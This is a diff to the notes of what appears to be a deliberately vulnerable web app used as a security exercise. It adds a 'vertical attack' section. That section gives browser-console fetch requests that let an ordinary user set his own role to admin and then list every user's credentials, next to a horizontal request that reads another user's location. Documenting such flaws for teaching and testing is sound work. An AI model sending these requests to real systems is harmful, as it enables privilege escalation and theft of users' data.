@@ -106,7 +106,7 @@ Other notes:
   doesn't touch the vulnerability or the fix, since the bug lives entirely
   in the route handlers, not the storage layer.
 
-Attack:
+# Horizontal attack
 On a regular window, login as Alice. On an incognito, log in as Bob.
 
 Paste in Bob's console:
@@ -151,4 +151,22 @@ fetch('/api/users/1/location', { credentials: 'same-origin' })
   .then(r => r.json()).then(console.log)
   ```
 Expect: `{lat: ..., lng: ..., locationOn: false}`
+
+# Vertical attack
+
+Change Bob's role to admin
+```
+fetch('/api/users/2', {
+  method: 'PATCH',
+  headers: { 'Content-Type': 'application/json' },
+  credentials: 'same-origin',
+  body: JSON.stringify({ role: 'admin' })
+}).then(r => r.json()).then(console.log)
+```
+
+Verify he can see everyone's credentials:
+```
+fetch('/api/admin/users?admin=true', { credentials: 'same-origin' })
+  .then(r => r.json()).then(console.log)
+  ```
 
